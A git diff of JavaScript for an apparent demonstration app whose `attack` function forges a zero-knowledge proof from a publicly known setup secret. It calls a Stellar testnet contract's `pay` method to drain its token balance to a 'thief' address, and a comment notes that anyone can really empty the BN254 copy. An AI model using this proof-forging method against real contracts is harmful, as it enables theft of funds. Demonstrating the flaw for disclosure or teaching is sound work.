@@ -9,8 +9,11 @@ export const xlm = (stroops) => (Number(stroops / 100_000n) / 100).toLocaleStrin
 export async function attack(demo, app) {
   const { network, thief, token, secret } = demo, ask = (...a) => simulate(network, thief, ...a);
   const commitment = BigInt(app.commitment);
-  const [held, spent] = (await Promise.all([ask(token, 'balance', [val.address(app.contract)]), ask(app.contract, 'spent', [val.u256(commitment)])])).map((x) => i128(x.result));
-  if (!held) throw new Error('Someone has already emptied this contract for real, because its secret is public. The transaction below shows one such payment.');
+  const reads = await Promise.all([ask(token, 'balance', [val.address(app.contract)]), ask(app.contract, 'spent', [val.u256(commitment)])]);
+  if (reads.some((r) => !r.ok)) throw new Error('Stellar testnet no longer has this contract. Testnet is wiped from time to time.');
+  const [held, spent] = reads.map((r) => i128(r.result));
+  // The secret is public, so anyone can really empty the BN254 copy. Say so instead of failing.
+  if (!held) return { paid: true, emptied: true, amount: BigInt(app.stolen ?? 0) };
   const keys = { ...Object.fromEntries(['alpha', 'beta', 'gamma', 'delta'].map((k) => [k, BigInt(secret[k])])), ic: secret.ic.map(BigInt) };
   const proof = forge(app.curve, keys, [commitment, await payeeField(thief), held, spent]);
   const r = await ask(app.contract, 'pay', [val.u256(commitment), val.address(thief), val.i128(held), val.bytesMap(proof)]);
